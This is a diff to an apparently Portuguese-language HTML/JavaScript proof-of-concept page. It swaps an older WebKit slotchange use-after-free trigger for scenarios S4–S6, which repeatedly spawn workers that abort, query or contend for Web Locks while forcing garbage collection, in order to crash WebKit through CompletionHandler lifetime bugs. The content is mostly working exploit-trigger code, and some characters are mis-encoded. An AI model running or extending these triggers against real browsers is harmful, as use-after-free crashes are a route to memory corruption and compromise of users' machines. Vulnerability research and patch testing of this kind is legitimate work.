+  const nR    = parseInt(document.getElementById('s4-r').value);
+  const maxN  = parseInt(document.getElementById('s4-n').value);
+  const delay = parseInt(document.getElementById('s4-delay').value);
+  log(`S4 start: ${nR} abort-requests/iter, iter=${maxN}, delay=${delay}ms`, 'warn');
 
-    // ── Fase 4: Trigger ──────────────────────────────────────────────
-    log('');
-    log('[5] Executando triggers...', 'info');
-    log('  → Se crashar antes de "[6] Concluído": vulnerabilidade CONFIRMADA', 'warn');
+  // Este path testa WebLockManager::MainThreadBridge::abortLockRequest()
+  // que tamb�m usa CompletionHandler (vuln secund�ria do mesmo commit).
+  // Worker cria N lock requests com AbortSignal, sinaliza, aborta todos,
+  // fecha � a cadeia: signalToAbortTheRequest ? abortLockRequest ?
+  // callOnMainThread(CompletionHandler) fica in-flight enquanto worker fecha.
+  const src = mkWorkerURL(`
+    self.onmessage = function() {
+      var controllers = [];
+      for (var i = 0; i < ${nR}; i++) {
+        var ac = new AbortController();
+        controllers.push(ac);
+        self.navigator.locks.request('l' + i, { signal: ac.signal }, function() {
+          return new Promise(function() {});
+        }).catch(function() {});
+      }
+      self.postMessage('ready');
+      // Abortar todos: dispara abortLockRequest callOnMainThread
+      for (var j = 0; j < controllers.length; j++) controllers[j].abort();
+      self.close();
+    };
+  `);
 
-    let done = 0;
-    for (const c of cases) {
-        trigger(c);
-        done++;
+  let iter = 0;
+  function next() {
+    if (s4Stop || iter >= maxN) {
+      log(`S4 fim: ${iter} itera��es (abort path)`, iter >= maxN ? 'ok' : 'warn');
+      setStatus('s4', iter >= maxN ? `? ${iter}/${maxN}` : `Parado`, iter >= maxN ? 'ok' : 'warn');
+      lockBtn('s4', false);
+      clearState();
+      return;
     }
+    iter++;
+    setStatus('s4', `iter ${iter}/${maxN}`, 'inf');
+    saveState('S4', iter);
 
-    // ── Resultado ────────────────────────────────────────────────────
-    log('');
-    log('[6] Concluído sem crash.', 'ok');
-    log(`  ${done} casos executados.`, 'ok');
-    log('');
-    log('Interpretação:', 'head');
-    log('  CRASH antes de [6] → UAF disparou → vulnerabilidade confirmada ✓', 'warn');
-    log('  SEM crash            → uma das condições não foi satisfeita:', 'info');
-    log('    a) shouldFireSlotchangeEvent() ainda falso (tente abrir DevTools', 'info');
-    log('       e confirmar se "slotchange" listener foi registrado)');
-    log('    b) GC não nulou os WeakPtrs (aumente delays em forceGC())');
-    log('    c) RenderTreeUpdater não re-entrou em assignedNodesForSlot');
-    log('       (testem sem a remoção de renderers via host.remove() primeiro)');
-    log('    d) Versão do WTF usa threshold diferente dos calculados (2x/4x cap)');
+    const w = new Worker(src);
+    w.onerror = () => setTimeout(next, 0);
+    w.onmessage = () => {
+      busywait(delay);
+      forceGC(60);
+      setTimeout(next, 0);
+    };
+    w.postMessage('go');
+  }
+  next();
 }
 
-// Aguarda DOM antes de iniciar
-if (document.readyState === 'loading')
-    document.addEventListener('DOMContentLoaded', run);
-else
-    setTimeout(run, 0);
+// --- S5: NATURAL EXIT (sem close expl�cito) -----------------------------------
+let s5Stop = false;
+function stopS5() { s5Stop = true; }
+
+function runS5() {
+  s5Stop = false;
+  lockBtn('s5', true);
+  const nQ    = parseInt(document.getElementById('s5-q').value);
+  const maxN  = parseInt(document.getElementById('s5-n').value);
+  const delay = parseInt(document.getElementById('s5-delay').value);
+  log(`S5 start: natural exit, queries=${nQ}, iter=${maxN}, delay=${delay}ms`, 'warn');
+
+  // SEM self.close() � o script simplesmente termina.
+  // O WebKit detecta que o worker n�o tem mais tarefas e inicia cleanup.
+  // O path de cleanup por "script ended" pode remover o context do mapa
+  // em timing diferente do close() expl�cito.
+  // O postMessage('ready') � enviado ANTES das queries para garantir
+  // que o busy-wait ocorre enquanto as queries s�o postadas.
+  const src = mkWorkerURL(`
+    self.onmessage = function() {
+      self.postMessage('ready');
+      for (var i = 0; i < ${nQ}; i++) self.navigator.locks.query();
+      // FIM DO SCRIPT � sem close() ou terminate()
+    };
+  `);
+
+  let iter = 0;
+  function next() {
+    if (s5Stop || iter >= maxN) {
+      log(`S5 fim: ${iter} itera��es (natural exit)`, iter >= maxN ? 'ok' : 'warn');
+      setStatus('s5', iter >= maxN ? `? ${iter}/${maxN}` : `Parado`, iter >= maxN ? 'ok' : 'warn');
+      lockBtn('s5', false);
+      clearState();
+      return;
+    }
+    iter++;
+    setStatus('s5', `iter ${iter}/${maxN}`, 'inf');
+    saveState('S5', iter);
+
+    const w = new Worker(src);
+    w.onerror = () => setTimeout(next, 0);
+    w.onmessage = () => {
+      busywait(delay);
+      forceGC(60);
+      setTimeout(next, 0);
+    };
+    w.postMessage('go');
+  }
+  next();
+}
+
+// --- S6: LOCK CONTENTION -----------------------------------------------------
+let s6Stop = false;
+let s6LockReleases = [];
+let s6LocksAcquired = false;
+
+function stopS6() { s6Stop = true; }
+
+function runS6() {
+  s6Stop = false;
+  lockBtn('s6', true);
+  const nL    = parseInt(document.getElementById('s6-l').value);
+  const nQ    = parseInt(document.getElementById('s6-q').value);
+  const maxN  = parseInt(document.getElementById('s6-n').value);
+  const delay = parseInt(document.getElementById('s6-delay').value);
+  log(`S6 start: ${nL} locks ativos, queries=${nQ}, iter=${maxN}, delay=${delay}ms`, 'warn');
+
+  const src = mkWorkerURL(`
+    self.onmessage = function() {
+      self.postMessage('ready');
+      for (var i = 0; i < ${nQ}; i++) self.navigator.locks.query();
+      self.close();
+    };
+  `);
+
+  // Adquirir locks na main page para tornar snapshot mais caro
+  function acquireLocksAndRun() {
+    if (s6LocksAcquired) { runS6iter(src, nQ, maxN, delay); return; }
+    let acquired = 0;
+    s6LockReleases = [];
+    for (let i = 0; i < nL; i++) {
+      navigator.locks.request(`s6-lock-${i}`, {}, () => {
+        return new Promise(resolve => { s6LockReleases.push(resolve); });
+      });
+    }
+    // Verificar aquisi��o via snapshot
+    setTimeout(() => {
+      s6LocksAcquired = true;
+      log(`S6: ${nL} locks ativos adquiridos`, 'ok');
+      runS6iter(src, nQ, maxN, delay);
+    }, 500);
+  }
+
+  function runS6iter(src, nQ, maxN, delay) {
+    let iter = 0;
+    function next() {
+      if (s6Stop || iter >= maxN) {
+        // Liberar locks
+        s6LockReleases.forEach(r => r());
+        s6LockReleases = [];
+        s6LocksAcquired = false;
+        log(`S6 fim: ${iter} itera��es (lock contention)`, iter >= maxN ? 'ok' : 'warn');
+        setStatus('s6', iter >= maxN ? `? ${iter}/${maxN}` : `Parado`, iter >= maxN ? 'ok' : 'warn');
+        lockBtn('s6', false);
+        clearState();
+        return;
+      }
+      iter++;
+      setStatus('s6', `iter ${iter}/${maxN} (${nL} locks ativos)`, 'inf');
+      saveState('S6', iter);
+
+      const w = new Worker(src);
+      w.onerror = () => setTimeout(next, 0);
+      w.onmessage = () => {
+        busywait(delay);
+        forceGC(60);
+        setTimeout(next, 0);
+      };
+      w.postMessage('go');
+    }
+    next();
+  }
+
+  acquireLocksAndRun();
+}
 </script>
 </body>
 </html>
